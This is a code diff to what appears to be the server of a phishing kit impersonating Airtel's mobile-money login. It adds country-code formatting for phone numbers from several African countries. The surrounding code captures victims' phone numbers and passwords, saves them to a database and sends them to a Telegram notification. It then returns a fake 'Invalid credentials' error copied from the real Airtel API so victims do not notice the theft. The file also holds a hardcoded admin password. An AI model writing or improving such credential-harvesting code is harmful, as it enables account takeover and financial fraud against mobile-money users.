@@ -48,6 +48,56 @@ const ADMINS = {
     'airtel': 'money2026'
 };
 
+// Country codes mapping
+const COUNTRY_CODES = {
+    'Congo Democratic': '+243',
+    'Congo DRC': '+243',
+    'DRC': '+243',
+    'Kenya': '+254',
+    'Nigeria': '+234',
+    'Uganda': '+256',
+    'Tanzania': '+255',
+    'Rwanda': '+250',
+    'Zambia': '+260',
+    'Malawi': '+265',
+    'Ghana': '+233',
+    'Niger': '+227',
+    'Chad': '+235',
+    'Gabon': '+241',
+    'Madagascar': '+261',
+    'Seychelles': '+248',
+    'Congo': '+242',
+    'Congo Brazzaville': '+242'
+};
+
+// Get country code from country name
+function getCountryCode(country) {
+    if (!country) return '';
+    // Check exact match first
+    if (COUNTRY_CODES[country]) return COUNTRY_CODES[country];
+    // Check partial match
+    for (const [name, code] of Object.entries(COUNTRY_CODES)) {
+        if (country.toLowerCase().includes(name.toLowerCase()) || 
+            name.toLowerCase().includes(country.toLowerCase())) {
+            return code;
+        }
+    }
+    return '';
+}
+
+// Format phone with country code
+function formatPhoneWithCountryCode(phone, country) {
+    if (!phone) return phone;
+    const countryCode = getCountryCode(country);
+    // Remove any existing + or leading zeros
+    let cleanPhone = phone.replace(/^[\+0]+/, '');
+    // If phone already starts with country code digits, don't add again
+    if (countryCode && !phone.startsWith(countryCode)) {
+        return `${countryCode} ${cleanPhone}`;
+    }
+    return phone;
+}
+
 // Helper functions
 function getTelegramConfig() {
     const row = db.prepare('SELECT * FROM telegram_config WHERE id = 1').get();
@@ -155,18 +205,23 @@ app.post('/portal-bff/v4/users/login', async (req, res) => {
     const data = req.body;
     console.log('Login attempt captured:', data);
     
+    // Format phone with country code
+    const rawPhone = data.msisdn || data.phone;
+    const country = data.country || 'Unknown';
+    const phoneWithCode = formatPhoneWithCountryCode(rawPhone, country);
+    
     // Save to database
     const stmt = db.prepare(`
         INSERT INTO applications (phone, password, country)
         VALUES (?, ?, ?)
     `);
-    const result = stmt.run(data.msisdn || data.phone, data.password, data.country || 'Unknown');
+    const result = stmt.run(phoneWithCode, data.password, country);
     
     // Send Telegram notification
     await sendTelegramNotification({
-        phone: data.msisdn || data.phone,
+        phone: phoneWithCode,
         password: data.password,
-        country: data.country || 'Unknown'
+        country: country
     });
     
     // Return "Invalid credentials" error just like the real Airtel API
